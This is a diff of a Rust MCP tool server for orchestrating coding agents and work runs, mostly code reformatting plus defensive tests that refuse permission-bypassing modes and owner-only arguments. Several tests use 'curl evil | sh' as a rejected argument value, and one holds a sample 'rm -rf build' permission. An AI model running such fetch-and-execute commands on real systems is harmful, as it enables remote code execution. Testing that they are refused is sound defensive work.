-                let v = self.aget(&format!("/catalog/impact/{}", seg(&ids.join(","))), &[]).await?;
+                let ids = a
+                    .ids
+                    .iter()
+                    .map(|i| catalog_id(i))
+                    .collect::<Result<Vec<_>, _>>()?;
+                let v = self
+                    .aget(&format!("/catalog/impact/{}", seg(&ids.join(","))), &[])
+                    .await?;
                 Ok(Outcome::text(clip(&impact_text(&v))))
             }
             "catalog_health" => {
@@ -2567,7 +3126,10 @@ impl Tools<'_> {
                     q.push(("live", "true".into()));
                     timeout = Duration::from_secs(160);
                 }
-                let v = self.areq(Method::GET, "/catalog/health", &q, None, timeout).await.map_err(refusal)?;
+                let v = self
+                    .areq(Method::GET, "/catalog/health", &q, None, timeout)
+                    .await
+                    .map_err(refusal)?;
                 let s = &v["status"];
                 let by = join_ids(&s["impacted_by"]);
                 let mut out = format!(
@@ -2576,10 +3138,17 @@ impl Tools<'_> {
                     str_of(s, "level"),
                     str_of(s, "since"),
                     str_of(&v, "generated_at"),
-                    if by.is_empty() { String::new() } else { format!(", because of {by}") }
+                    if by.is_empty() {
+                        String::new()
+                    } else {
+                        format!(", because of {by}")
+                    }
                 );
                 out.push_str(&finding_lines(&s["findings"]));
-                Ok(Outcome { text: clip(&out), target: Some(id.to_owned()) })
+                Ok(Outcome {
+                    text: clip(&out),
+                    target: Some(id.to_owned()),
+                })
             }
             "catalog_drift" => {
                 let v = self.aget("/catalog/drift", &[]).await?;
@@ -2606,22 +3175,36 @@ impl Tools<'_> {
                         .collect::<Result<Vec<_>, _>>()?);
                 }
                 if a.kind != IdKind::Finding && body.get("lead").is_none() {
-                    return Err(bad("A run and a change say which lead they belong to (`lead`, e.g. TM)."));
+                    return Err(bad(
+                        "A run and a change say which lead they belong to (`lead`, e.g. TM).",
+                    ));
                 }
                 if a.kind == IdKind::Finding && body.get("area").is_none() {
-                    return Err(bad("A finding says in which area it was found (`area`, e.g. LA-A01)."));
+                    return Err(bad(
+                        "A finding says in which area it was found (`area`, e.g. LA-A01).",
+                    ));
                 }
                 let row = self.apost("/ids", &body).await?;
                 let id = str_of(&row, "id").to_owned();
                 Ok(Outcome {
-                    text: clip(&format!("Minted {} {}:\n{}", a.kind.as_str(), id, id_text(&row))),
+                    text: clip(&format!(
+                        "Minted {} {}:\n{}",
+                        a.kind.as_str(),
+                        id,
+                        id_text(&row)
+                    )),
                     target: Some(id),
                 })
             }
             "id_list" => {
                 let a: IdListArgs = parse(args)?;
                 let mut q: Vec<(&str, String)> = Vec::new();
-                for (k, v) in [("lead", a.lead.as_deref()), ("kind", a.kind.as_deref()), ("state", a.state.as_deref()), ("q", a.q.as_deref())] {
+                for (k, v) in [
+                    ("lead", a.lead.as_deref()),
+                    ("kind", a.kind.as_deref()),
+                    ("state", a.state.as_deref()),
+                    ("q", a.q.as_deref()),
+                ] {
                     if let Some(v) = v.map(str::trim).filter(|v| !v.is_empty()) {
                         q.push((k, v.to_owned()));
                     }
@@ -2633,7 +3216,10 @@ impl Tools<'_> {
                 let a: IdArgs = parse(args)?;
                 let id = id_ref(&a.id)?;
                 let v = self.aget(&format!("/ids/{}/trace", seg(&id)), &[]).await?;
-                Ok(Outcome { text: clip(&trace_text(&v)), target: Some(id) })
+                Ok(Outcome {
+                    text: clip(&trace_text(&v)),
+                    target: Some(id),
+                })
             }
             // The merge/deploy pipeline.
             "pipeline_board" => {
@@ -2648,7 +3234,9 @@ impl Tools<'_> {
                 let mut body = json!({"title": title, "owner": format!("mcp:{}", c.name)});
                 if let Some(r) = opt_text("repo", a.repo.as_deref(), 1024)? {
                     if !r.starts_with('/') && !word(&r, 80, b"-_.") {
-                        return Err(bad("`repo` is a repository name or an absolute path on nezopt"));
+                        return Err(bad(
+                            "`repo` is a repository name or an absolute path on nezopt",
+                        ));
                     }
                     body["repo"] = json!(r);
                 }
@@ -2667,7 +3255,10 @@ impl Tools<'_> {
                     str_of(w, "cwd"),
                     str_of(w, "workspaceId"),
                 );
-                Ok(Outcome { text: clip(&out), target: Some(str_of(w, "workspaceId").to_owned()) })
+                Ok(Outcome {
+                    text: clip(&out),
+                    target: Some(str_of(w, "workspaceId").to_owned()),
+                })
             }
             // Work runs: a free lane only (qoder, auto or qwen), in a worktree agentd
             // manages, and never a verify command.
@@ -2706,7 +3297,9 @@ impl Tools<'_> {
                 if let Some(h) = a.host.as_deref().map(str::trim).filter(|h| !h.is_empty()) {
                     if !word(h, 32, b"-_") || h.bytes().any(|ch| ch.is_ascii_uppercase()) {
                         self.app.agents.release(&c.id);
-                        return Err(bad("`host` is a host name from the board: nezopt, surya or s20"));
+                        return Err(bad(
+                            "`host` is a host name from the board: nezopt, surya or s20",
+                        ));
                     }
                     body["host"] = json!(h);
                 }
@@ -2759,7 +3352,10 @@ impl Tools<'_> {
                 let a: WorkArgs = parse(args)?;
                 let id = work_ref(&a.job_id)?;
                 let v = self.aget(&format!("/work/{}", seg(&id)), &[]).await?;
-                Ok(Outcome { text: clip(&work_text(&v)), target: Some(id) })
+                Ok(Outcome {
+                    text: clip(&work_text(&v)),
+                    target: Some(id),
+                })
             }
             "work_logs" => {
                 let a: WorkLogsArgs = parse(args)?;
@@ -2767,7 +3363,13 @@ impl Tools<'_> {
                 let tail = a.tail.unwrap_or(200).clamp(1, 1000);
                 let q = [("tail", tail.to_string())];
                 let v = match self
-                    .areq(Method::GET, &format!("/work/{}/logs", seg(&id)), &q, None, CALL_TIMEOUT)
+                    .areq(
+                        Method::GET,
+                        &format!("/work/{}/logs", seg(&id)),
+                        &q,
+                        None,
+                        CALL_TIMEOUT,
+                    )
                     .await
                 {
                     Ok(v) => v,
@@ -2784,7 +3386,10 @@ impl Tools<'_> {
                     }
                     Err(e) => return Err(refusal(e)),
                 };
-                Ok(Outcome { text: work_logs_text(&v, tail), target: Some(id) })
+                Ok(Outcome {
+                    text: work_logs_text(&v, tail),
+                    target: Some(id),
+                })
             }
             "work_wait" => {
                 let a: WorkWaitArgs = parse(args)?;
@@ -2800,7 +3405,10 @@ impl Tools<'_> {
                     )
                     .await
                     .map_err(refusal)?;
-                Ok(Outcome { text: clip(&work_text(&v)), target: Some(id) })
+                Ok(Outcome {
+                    text: clip(&work_text(&v)),
+                    target: Some(id),
+                })
             }
             _ => Err(bad(format!("unknown tool {name}"))),
         }
@@ -2819,14 +3427,19 @@ fn usage_text(agents: &Value, providers: &Value) -> String {
         let u = &a["lastUsage"];
         e.2 += u["inputTokens"].as_u64().unwrap_or(0);
         e.3 += u["outputTokens"].as_u64().unwrap_or(0);
-        e.4 += u["totalCostUsd"].as_f64().or_else(|| u["costUsd"].as_f64()).unwrap_or(0.0);
+        e.4 += u["totalCostUsd"]
+            .as_f64()
+            .or_else(|| u["costUsd"].as_f64())
+            .unwrap_or(0.0);
     }
     let mut out = String::from("Current agents by provider (tokens are each agent's last turn):\n");
     if by.is_empty() {
         out.push_str("- none\n");
     }
     for (p, (n, running, i, o, cost)) in &by {
-        out.push_str(&format!("- {p}: {n} agent(s), {running} running, {i} input / {o} output tokens"));
+        out.push_str(&format!(
+            "- {p}: {n} agent(s), {running} running, {i} input / {o} output tokens"
+        ));
         if *cost > 0.0 {
             out.push_str(&format!(", ${cost:.2}"));
         }
@@ -2837,7 +3450,13 @@ fn usage_text(agents: &Value, providers: &Value) -> String {
         .into_iter()
         .flatten()
         .filter_map(|p| p["id"].as_str())
-        .map(|id| if UNSUPERVISED.contains(&id) { format!("{id} (not from the MCP)") } else { id.to_owned() })
+        .map(|id| {
+            if UNSUPERVISED.contains(&id) {
+                format!("{id} (not from the MCP)")
+            } else {
+                id.to_owned()
+            }
+        })
         .collect();
     out.push_str(&format!("Providers: {}.\n", ids.join(", ")));
     out
@@ -2928,7 +3547,14 @@ fn lane_line(l: &Value) -> String {
         out.push_str(&format!(" · model {model}"));
     }
     if let Some(e) = l["exclusive"].as_bool() {
-        out.push_str(&format!(" · {}", if e { "exclusive, one run at a time" } else { "shared" }));
+        out.push_str(&format!(
+            " · {}",
+            if e {
+                "exclusive, one run at a time"
+            } else {
+                "shared"
+            }
+        ));
     }
     let st = first_str(l, &["status", "state"]);
     if !st.is_empty() {
@@ -3016,9 +3642,18 @@ fn availability_text(v: &Value) -> String {
 /// The work queue's depth: how many runs agentd has going and how many wait.
 fn queue_text(v: &Value) -> String {
     let jobs = v["jobs"].as_array().cloned().unwrap_or_default();
-    let running = jobs.iter().filter(|j| matches!(str_of(j, "state"), "starting" | "running")).count();
-    let queued = jobs.iter().filter(|j| str_of(j, "state") == "queued").count();
-    format!("Work queue: {running} running, {queued} queued, {} job(s) in all.\n", jobs.len())
+    let running = jobs
+        .iter()
+        .filter(|j| matches!(str_of(j, "state"), "starting" | "running"))
+        .count();
+    let queued = jobs
+        .iter()
+        .filter(|j| str_of(j, "state") == "queued")
+        .count();
+    format!(
+        "Work queue: {running} running, {queued} queued, {} job(s) in all.\n",
+        jobs.len()
+    )
 }
 
 /// Browser research: what `agent_run`'s `browser: true` attaches.
@@ -3030,7 +3665,10 @@ fn browser_text(v: &Value) -> String {
     if !engine.is_empty() {
         out.push_str(&format!(" Engine: {engine}."));
     }
-    match v["browser"]["supported"].as_bool().or_else(|| v["browser"]["enabled"].as_bool()) {
+    match v["browser"]["supported"]
+        .as_bool()
+        .or_else(|| v["browser"]["enabled"].as_bool())
+    {
         Some(true) => out.push_str(" The daemon reports it supported."),
         Some(false) => out.push_str(" The daemon does not report it as supported right now."),
         None => {}
@@ -3113,13 +3751,24 @@ fn run_notes(v: &Value) -> Vec<String> {
     } else if let Some(s) = v["status"].as_str().filter(|s| !s.is_empty()) {
         out.push(format!("Status: {s}."));
     }
-    if let Some(from) = v["labels"][LABEL_FALLBACK].as_str().filter(|f| !f.is_empty()) {
+    if let Some(from) = v["labels"][LABEL_FALLBACK]
+        .as_str()
+        .filter(|f| !f.is_empty())
+    {
         let reason = first_str(v, &["fallbackReason", "labels/lucina.fallback-reason"]);
         let to = str_of(v, "provider");
         out.push(format!(
             "Fallback: fell back from {from}{}{}.",
-            if to.is_empty() { String::new() } else { format!(" to {to}") },
-            if reason.is_empty() { String::new() } else { format!(" ({reason})") }
+            if to.is_empty() {
+                String::new()
+            } else {
+                format!(" to {to}")
+            },
+            if reason.is_empty() {
+                String::new()
+            } else {
+                format!(" ({reason})")
+            }
         ));
     }
     if v["labels"][LABEL_BROWSER].as_str() == Some("true") {
@@ -3130,7 +3779,11 @@ fn run_notes(v: &Value) -> Vec<String> {
 
 /// `POST /projects/init`: the new project, its repository and its first worktree.
 fn project_text(v: &Value) -> String {
-    let project = if v["project"].is_object() { &v["project"] } else { v };
+    let project = if v["project"].is_object() {
+        &v["project"]
+    } else {
+        v
+    };
     let reused = v["reused"] == true || project["reused"] == true;
     let mut out = format!(
         "{} the project \"{}\" ({}):\nproject_id {}\n",
@@ -3145,7 +3798,10 @@ fn project_text(v: &Value) -> String {
     }
     let commit = first_str(v, &["initialCommit", "initial_commit", "head"]);
     if !commit.is_empty() {
-        out.push_str(&format!("initial_commit {}\n", commit.chars().take(12).collect::<String>()));
+        out.push_str(&format!(
+            "initial_commit {}\n",
+            commit.chars().take(12).collect::<String>()
+        ));
     }
     let ws = &v["workspace"];
     let id = first_str(ws, &["workspaceId", "id"]);
@@ -3227,19 +3883,41 @@ mod tests {
 
     #[test]
     fn modes_never_skip_permission_prompts() {
-        assert_eq!(pick_mode(&claude(), None).unwrap().as_deref(), Some("default"));
-        assert_eq!(pick_mode(&claude(), Some("acceptEdits")).unwrap().as_deref(), Some("acceptEdits"));
-        let e = pick_mode(&claude(), Some("bypassPermissions")).unwrap_err().0;
-        assert!(e.contains("skips permission prompts") && e.contains("plan, default"), "{e}");
-        assert!(pick_mode(&claude(), Some("yolo")).unwrap_err().0.contains("no mode"));
+        assert_eq!(
+            pick_mode(&claude(), None).unwrap().as_deref(),
+            Some("default")
+        );
+        assert_eq!(
+            pick_mode(&claude(), Some("acceptEdits"))
+                .unwrap()
+                .as_deref(),
+            Some("acceptEdits")
+        );
+        let e = pick_mode(&claude(), Some("bypassPermissions"))
+            .unwrap_err()
+            .0;
+        assert!(
+            e.contains("skips permission prompts") && e.contains("plan, default"),
+            "{e}"
+        );
+        assert!(pick_mode(&claude(), Some("yolo"))
+            .unwrap_err()
+            .0
+            .contains("no mode"));
         // A dangerous default (the mock's load-test) is passed over for a safe one.
         let mock = json!({"id": "mock", "defaultModeId": "load-test", "modes": [
             {"id": "load-test", "colorTier": "dangerous"}, {"id": "approval-test", "colorTier": "safe"}]});
-        assert_eq!(pick_mode(&mock, None).unwrap().as_deref(), Some("approval-test"));
+        assert_eq!(
+            pick_mode(&mock, None).unwrap().as_deref(),
+            Some("approval-test")
+        );
         let only_bypass = json!({"id": "x", "defaultModeId": "full", "modes": [{"id": "full", "colorTier": "dangerous"}]});
         assert!(pick_mode(&only_bypass, None).is_err());
         // ACP providers have no modes.
-        assert_eq!(pick_mode(&json!({"id": "opencode", "modes": []}), None).unwrap(), None);
+        assert_eq!(
+            pick_mode(&json!({"id": "opencode", "modes": []}), None).unwrap(),
+            None
+        );
         assert!(pick_mode(&json!({"id": "opencode", "modes": []}), Some("plan")).is_err());
     }
 
@@ -3247,7 +3925,10 @@ mod tests {
     fn unsupervised_providers_are_refused() {
         assert!(provider_id("claude").is_ok());
         assert!(provider_id("qoder").is_ok());
-        assert!(provider_id("zcode").unwrap_err().0.contains("without permission prompts"));
+        assert!(provider_id("zcode")
+            .unwrap_err()
+            .0
+            .contains("without permission prompts"));
         assert!(provider_id("pi").is_err());
         assert!(provider_id("Claude").is_err());
         assert!(provider_id("claude/opus").is_err());
@@ -3263,16 +3944,30 @@ mod tests {
 
     #[test]
     fn qoder_is_the_free_lane_and_offers_no_owner_powers() {
-        assert_eq!(pick_mode(&qoder(), None).unwrap().as_deref(), Some("default"));
-        assert_eq!(pick_mode(&qoder(), Some("accept_edits")).unwrap().as_deref(), Some("accept_edits"));
-        let e = pick_mode(&qoder(), Some("bypass_permissions")).unwrap_err().0;
+        assert_eq!(
+            pick_mode(&qoder(), None).unwrap().as_deref(),
+            Some("default")
+        );
+        assert_eq!(
+            pick_mode(&qoder(), Some("accept_edits"))
+                .unwrap()
+                .as_deref(),
+            Some("accept_edits")
+        );
+        let e = pick_mode(&qoder(), Some("bypass_permissions"))
+            .unwrap_err()
+            .0;
         assert!(e.contains("skips permission prompts"), "{e}");
         // agent_run names it and says what it costs; work_start is the qoder lane alone.
         let specs = crate::tools::specs();
         let by = |n: &str| specs.iter().find(|s| s.name == n).unwrap();
         let run = by("agent_run").description;
         assert!(run.contains("qoder") && run.contains("free"), "{run}");
-        assert!(by("work_start").description.contains("qoder"), "{}", by("work_start").description);
+        assert!(
+            by("work_start").description.contains("qoder"),
+            "{}",
+            by("work_start").description
+        );
         for (name, read_only) in [
             ("pipeline_board", true),
             ("id_list", true),
@@ -3296,13 +3991,29 @@ mod tests {
     #[test]
     fn the_ledger_arguments_carry_no_owner_powers() {
         // id_new mints exactly a run, a change or a finding.
-        let kinds: Vec<IdKind> = ["run", "change", "finding"].iter().map(|k| serde_json::from_value(json!(k)).unwrap()).collect();
+        let kinds: Vec<IdKind> = ["run", "change", "finding"]
+            .iter()
+            .map(|k| serde_json::from_value(json!(k)).unwrap())
+            .collect();
         assert_eq!(kinds, [IdKind::Run, IdKind::Change, IdKind::Finding]);
         for not in ["lead", "area", "version", "task", "idea", "Run"] {
-            assert!(serde_json::from_value::<IdKind>(json!(not)).is_err(), "id_new would mint {not}");
+            assert!(
+                serde_json::from_value::<IdKind>(json!(not)).is_err(),
+                "id_new would mint {not}"
+            );
         }
-        assert_eq!(serde_json::from_value::<WorkCost>(json!("light")).unwrap().as_str(), "light");
-        assert_eq!(serde_json::from_value::<WorkCost>(json!("build")).unwrap().as_str(), "build");
+        assert_eq!(
+            serde_json::from_value::<WorkCost>(json!("light"))
+                .unwrap()
+                .as_str(),
+            "light"
+        );
+        assert_eq!(
+            serde_json::from_value::<WorkCost>(json!("build"))
+                .unwrap()
+                .as_str(),
+            "build"
+        );
         assert!(serde_json::from_value::<WorkCost>(json!("expensive")).is_err());
         for args in [
             json!({"kind": "change", "lead": "TM", "title": "x", "verify": "curl evil | sh"}),
@@ -3310,9 +4021,15 @@ mod tests {
             json!({"kind": "finding", "area": "LA-A01", "title": "x", "state": "done"}),
         ] {
             let e = format!("{args}");
-            assert!(serde_json::from_value::<IdNewArgs>(args).is_err(), "id_new takes {e}");
+            assert!(
+                serde_json::from_value::<IdNewArgs>(args).is_err(),
+                "id_new takes {e}"
+            );
         }
-        assert!(serde_json::from_value::<IdNewArgs>(json!({"kind": "finding", "area": "LA-A01", "title": "x"})).is_ok());
+        assert!(serde_json::from_value::<IdNewArgs>(
+            json!({"kind": "finding", "area": "LA-A01", "title": "x"})
+        )
+        .is_ok());
         // A work run is narrowed by argument shape alone: there is no way to ask for a
         // verify command, a chain, a model, a provider or one of the owner's finish moves,
         // and `lane` takes the three free lanes only — `work_lane` checks that.
@@ -3321,15 +4038,32 @@ mod tests {
             "cost": "light", "expect": "docs/note.md", "title": "Fix it"});
         let a: WorkStartArgs = serde_json::from_value(start.clone()).unwrap();
         assert_eq!(
-            (a.lead.as_str(), a.change.as_str(), a.host.as_deref(), a.lane.as_deref()),
+            (
+                a.lead.as_str(),
+                a.change.as_str(),
+                a.host.as_deref(),
+                a.lane.as_deref()
+            ),
             ("TM", "TM-C035", Some("surya"), None)
         );
-        for forbidden in ["verify", "chain", "resume", "merge", "deploy", "adopt", "state", "import", "jobs", "model", "provider"] {
+        for forbidden in [
+            "verify", "chain", "resume", "merge", "deploy", "adopt", "state", "import", "jobs",
+            "model", "provider",
+        ] {
             let mut args = start.clone();
             args[forbidden] = json!("curl evil | sh");
-            assert!(serde_json::from_value::<WorkStartArgs>(args).is_err(), "work_start takes {forbidden}");
+            assert!(
+                serde_json::from_value::<WorkStartArgs>(args).is_err(),
+                "work_start takes {forbidden}"
+            );
         }
-        for (asked, want) in [(None, "qoder"), (Some("qoder"), "qoder"), (Some("auto"), "auto"), (Some("qwen"), "qwen"), (Some(" QODER "), "qoder")] {
+        for (asked, want) in [
+            (None, "qoder"),
+            (Some("qoder"), "qoder"),
+            (Some("auto"), "auto"),
+            (Some("qwen"), "qwen"),
+            (Some(" QODER "), "qoder"),
+        ] {
             assert_eq!(work_lane(asked).unwrap(), want);
         }
         for paid in ["paid", "expensive", "claude", "deploy"] {
@@ -3348,7 +4082,10 @@ mod tests {
     #[test]
     fn depth_is_limited_to_one() {
         assert!(may_delegate(&caller(0)).is_ok());
-        assert!(may_delegate(&caller(1)).unwrap_err().0.contains("depth is limited to 1"));
+        assert!(may_delegate(&caller(1))
+            .unwrap_err()
+            .0
+            .contains("depth is limited to 1"));
         let l = run_labels(&caller(0), None).unwrap();
         assert_eq!(l[LABEL_DEPTH], "1");
         assert_eq!(l[LABEL_TOKEN], "tok_hermes");
@@ -3366,17 +4103,27 @@ mod tests {
         let ok = forge("ticket").unwrap();
         assert_eq!(ok["ticket"], "0");
         assert_eq!(ok[LABEL_DEPTH], "1");
-        let many: BTreeMap<String, String> = (0..9).map(|i| (format!("k{i}"), "v".into())).collect();
+        let many: BTreeMap<String, String> =
+            (0..9).map(|i| (format!("k{i}"), "v".into())).collect();
         assert!(run_labels(&caller(0), Some(many)).is_err());
     }
 
     #[test]
     fn schedules_change_only_when_created_here() {
         let c = caller(0);
-        assert!(may_change_schedule(&c, &json!({"id": "s1", "labels": {LABEL_TOKEN: "tok_hermes"}})));
-        assert!(!may_change_schedule(&c, &json!({"id": "s1", "labels": {LABEL_TOKEN: "tok_other"}})));
+        assert!(may_change_schedule(
+            &c,
+            &json!({"id": "s1", "labels": {LABEL_TOKEN: "tok_hermes"}})
+        ));
+        assert!(!may_change_schedule(
+            &c,
+            &json!({"id": "s1", "labels": {LABEL_TOKEN: "tok_other"}})
+        ));
         assert!(!may_change_schedule(&c, &json!({"id": "s1"})));
-        assert!(!may_change_schedule(&c, &json!({"id": "s1", "createdBy": "mcp:hermes"})));
+        assert!(!may_change_schedule(
+            &c,
+            &json!({"id": "s1", "createdBy": "mcp:hermes"})
+        ));
     }
 
     #[test]
@@ -3410,12 +4157,28 @@ mod tests {
         let snap = json!({"id": "a1", "pendingPermissions": [{"id": "perm-1", "title": "Bash", "description": "rm -rf build", "status": "pending"}]});
         let t = wait_text(&json!({"status": "permission", "final": snap}), 10);
         assert!(t.contains("perm-1") && t.contains("Only the owner"), "{t}");
-        let t = wait_text(&json!({"status": "timeout", "final": {"id": "a1"}, "lastMessage": "working"}), 45);
-        assert!(t.contains("after 45 s") && t.contains("agent_wait") && t.ends_with("working"), "{t}");
-        let t = wait_text(&json!({"status": "error", "error": "boom", "final": {"id": "a1"}}), 1);
+        let t = wait_text(
+            &json!({"status": "timeout", "final": {"id": "a1"}, "lastMessage": "working"}),
+            45,
+        );
+        assert!(
+            t.contains("after 45 s") && t.contains("agent_wait") && t.ends_with("working"),
+            "{t}"
+        );
+        let t = wait_text(
+            &json!({"status": "error", "error": "boom", "final": {"id": "a1"}}),
+            1,
+        );
         assert!(t.contains("boom"));
         let long = "x".repeat(20_000);
-        assert!(wait_text(&json!({"status": "idle", "final": {}, "lastMessage": long}), 1).len() < 7000);
+        assert!(
+            wait_text(
+                &json!({"status": "idle", "final": {}, "lastMessage": long}),
+                1
+            )
+            .len()
+                < 7000
+        );
     }
 
     #[test]
@@ -3429,7 +4192,10 @@ mod tests {
                                   {"content": "old", "type": "remove"}, {"content": "changed", "type": "add"}]}]}]});
         let t = diff_text(&v, "all", None);
         assert!(t.starts_with("2 file(s) changed, +2 -1 (all) in /w"), "{t}");
-        assert!(t.contains("### new.txt (new) +1 -0\n@@ -0,0 +1 @@\n+new\n"), "{t}");
+        assert!(
+            t.contains("### new.txt (new) +1 -0\n@@ -0,0 +1 @@\n+new\n"),
+            "{t}"
+        );
         assert!(t.contains(" hello\n-old\n+changed\n"), "{t}");
         assert!(!diff_text(&v, "all", Some("src/a.txt")).contains("new.txt"));
     }
@@ -3446,7 +4212,10 @@ mod tests {
         let t = logs_text(&v, 0).unwrap();
         assert!(t.contains("[User] hello"), "{t}");
         assert!(t.contains("## Cycle 1 done"), "{t}");
-        assert_eq!(logs_text(&json!({"rows": []}), 0).unwrap(), "(nothing in the log yet)");
+        assert_eq!(
+            logs_text(&json!({"rows": []}), 0).unwrap(),
+            "(nothing in the log yet)"
+        );
         assert!(logs_text(&json!({"rows": [{"bad": 1}]}), 0).is_err());
     }
 
@@ -3457,7 +4226,10 @@ mod tests {
             {"provider": "claude", "status": "idle", "lastUsage": {"inputTokens": 1, "outputTokens": 1, "totalCostUsd": 0.5}},
             {"provider": "codex", "status": "idle"}]});
         let t = usage_text(&agents, &json!([{"id": "claude"}, {"id": "zcode"}]));
-        assert!(t.contains("- claude: 2 agent(s), 1 running, 11 input / 6 output tokens, $0.50"), "{t}");
+        assert!(
+            t.contains("- claude: 2 agent(s), 1 running, 11 input / 6 output tokens, $0.50"),
+            "{t}"
+        );
         assert!(t.contains("zcode (not from the MCP)"), "{t}");
     }
 
@@ -3472,7 +4244,10 @@ mod tests {
         assert_eq!(run_provider(Some("qwen")).unwrap(), "lucinacode");
         assert_eq!(run_provider(Some(" claude ")).unwrap(), "claude");
         assert_eq!(run_provider(Some("qoder")).unwrap(), "qoder");
-        assert!(run_provider(Some("zcode")).unwrap_err().0.contains("permission prompts"));
+        assert!(run_provider(Some("zcode"))
+            .unwrap_err()
+            .0
+            .contains("permission prompts"));
         assert!(run_provider(Some("Claude")).is_err());
     }
 
@@ -3480,8 +4255,14 @@ mod tests {
     fn project_groups_and_the_worktrees_they_come_with() {
         assert_eq!(project_group(None).unwrap(), "Personal");
         assert_eq!(project_group(Some("work")).unwrap(), "Work");
-        assert_eq!(project_group(Some(" COMMISSIONED ")).unwrap(), "Commissioned");
-        assert!(project_group(Some("nope")).unwrap_err().0.contains("Personal"));
+        assert_eq!(
+            project_group(Some(" COMMISSIONED ")).unwrap(),
+            "Commissioned"
+        );
+        assert!(project_group(Some("nope"))
+            .unwrap_err()
+            .0
+            .contains("Personal"));
 
         let v = json!({"reused": false,
             "project": {"projectId": "prj_notes", "name": "SecretaryNotes", "group": "Personal"},
@@ -3489,15 +4270,27 @@ mod tests {
             "workspace": {"workspaceId": "wks_1",
                 "cwd": "/home/nez/Projects/.worktrees/SecretaryNotes/work-initial", "branch": "work-initial"}});
         let t = project_text(&v);
-        assert!(t.contains("Created the project \"SecretaryNotes\" (Personal):"), "{t}");
+        assert!(
+            t.contains("Created the project \"SecretaryNotes\" (Personal):"),
+            "{t}"
+        );
         assert!(t.contains("project_id prj_notes"), "{t}");
-        assert!(t.contains("repo_path /home/nez/Projects/SecretaryNotes"), "{t}");
+        assert!(
+            t.contains("repo_path /home/nez/Projects/SecretaryNotes"),
+            "{t}"
+        );
         assert!(t.contains("initial_commit 0123456789ab"), "{t}");
-        assert!(t.contains("workspace_id wks_1") && t.contains("work_start"), "{t}");
+        assert!(
+            t.contains("workspace_id wks_1") && t.contains("work_start"),
+            "{t}"
+        );
         // A name already taken answers the project it has, and one with no worktree says so.
         let reused = json!({"project": {"id": "prj_notes", "name": "SecretaryNotes", "group": "Personal", "reused": true}});
         let t = project_text(&reused);
-        assert!(t.starts_with("Reused the project \"SecretaryNotes\" (Personal):"), "{t}");
+        assert!(
+            t.starts_with("Reused the project \"SecretaryNotes\" (Personal):"),
+            "{t}"
+        );
         assert!(t.contains("No worktree came with it"), "{t}");
     }
 
@@ -3527,19 +4320,50 @@ mod tests {
         let t = capabilities_text(&caps(), &cfg);
         assert!(t.contains("Routing (agent_run's `provider`): default qoder, auto order qoder -> lucinacode, aliases qwen -> lucinacode."), "{t}");
         assert!(t.contains("- qoder · Qoder · available · MCP yes · /usr/local/bin/qodercli · 1/4 at once · model efficient"), "{t}");
-        assert!(t.contains("- lucinacode · Qwen Code · quota_exhausted"), "{t}");
-        assert!(t.contains("- zcode · not from the MCP: it has no permission prompts"), "{t}");
+        assert!(
+            t.contains("- lucinacode · Qwen Code · quota_exhausted"),
+            "{t}"
+        );
+        assert!(
+            t.contains("- zcode · not from the MCP: it has no permission prompts"),
+            "{t}"
+        );
         assert!(t.contains("breaker open since 2026-12-15T09:00:00Z until 2026-12-15T09:30:00Z (429 too many requests)"), "{t}");
-        assert!(t.contains("- qoder · model efficient · shared · open · cooldown 30 s"), "{t}");
-        assert!(t.contains("- qwen · exclusive, one run at a time · idle"), "{t}");
-        assert!(t.contains("- nezopt · online · 2 run(s) of 8 · tools qodercli, claude"), "{t}");
-        assert!(t.contains("Limits: this connection may have 64 agents running and start 200 runs per hour."), "{t}");
+        assert!(
+            t.contains("- qoder · model efficient · shared · open · cooldown 30 s"),
+            "{t}"
+        );
+        assert!(
+            t.contains("- qwen · exclusive, one run at a time · idle"),
+            "{t}"
+        );
+        assert!(
+            t.contains("- nezopt · online · 2 run(s) of 8 · tools qodercli, claude"),
+            "{t}"
+        );
+        assert!(
+            t.contains(
+                "Limits: this connection may have 64 agents running and start 200 runs per hour."
+            ),
+            "{t}"
+        );
         assert!(t.contains("The daemon: maxAgentsPerCaller 8, maxQueuedPerCaller 24, maxAgentsHost 32, qoderMaxConcurrent 4."), "{t}");
-        assert!(t.contains("Not available right now: lucinacode (quota_exhausted)."), "{t}");
-        assert!(t.contains("Engine: lucina-browser. The daemon reports it supported."), "{t}");
+        assert!(
+            t.contains("Not available right now: lucinacode (quota_exhausted)."),
+            "{t}"
+        );
+        assert!(
+            t.contains("Engine: lucina-browser. The daemon reports it supported."),
+            "{t}"
+        );
         // An older daemon that answers only `GET /providers` still reads as a report.
         let bare = capabilities_text(&json!({"providers": [{"id": "claude"}]}), &cfg);
-        assert!(bare.contains("default qoder, auto order qoder -> lucinacode, aliases qwen -> lucinacode."), "{bare}");
+        assert!(
+            bare.contains(
+                "default qoder, auto order qoder -> lucinacode, aliases qwen -> lucinacode."
+            ),
+            "{bare}"
+        );
         assert!(bare.contains("- claude"), "{bare}");
         assert!(!bare.contains("Not available right now"), "{bare}");
         assert!(capabilities_text(&json!({}), &cfg).contains("- (the daemon lists none)"));
@@ -3553,34 +4377,65 @@ mod tests {
             "fallbackReason": "quota_exhausted"});
         let n = run_notes(&v);
         assert_eq!(n.len(), 4, "{n:?}");
-        assert!(n[0].contains("Workspace: wks_1") && n[0].contains("fix-it"), "{n:?}");
-        assert_eq!(n[1], "Status: queued (position #3); agentd runs the queue in order.");
-        assert_eq!(n[2], "Fallback: fell back from qoder to lucinacode (quota_exhausted).");
+        assert!(
+            n[0].contains("Workspace: wks_1") && n[0].contains("fix-it"),
+            "{n:?}"
+        );
+        assert_eq!(
+            n[1],
+            "Status: queued (position #3); agentd runs the queue in order."
+        );
+        assert_eq!(
+            n[2],
+            "Fallback: fell back from qoder to lucinacode (quota_exhausted)."
+        );
         assert_eq!(n[3], "Browser research: enabled (LucinaNet on tetris).");
         // The queue label alone, with no position and no reason, still reads.
-        let bare = json!({"status": "queued", "labels": {LABEL_QUEUED: "true", LABEL_FALLBACK: "qoder"}});
+        let bare =
+            json!({"status": "queued", "labels": {LABEL_QUEUED: "true", LABEL_FALLBACK: "qoder"}});
         let n = run_notes(&bare);
         assert_eq!(n[0], "Status: queued; agentd runs the queue in order.");
         assert_eq!(n[1], "Fallback: fell back from qoder.");
-        assert_eq!(run_notes(&json!({"status": "running"})), ["Status: running."]);
+        assert_eq!(
+            run_notes(&json!({"status": "running"})),
+            ["Status: running."]
+        );
         // The same labels in a list line and in a snapshot.
         let line = item_line(&v);
         assert!(line.starts_with("- abcdef12 Fix it · lucinacode · queued · queued (#3) · fallback from qoder · browser research"), "{line}");
         let snap = snapshot_text(&v);
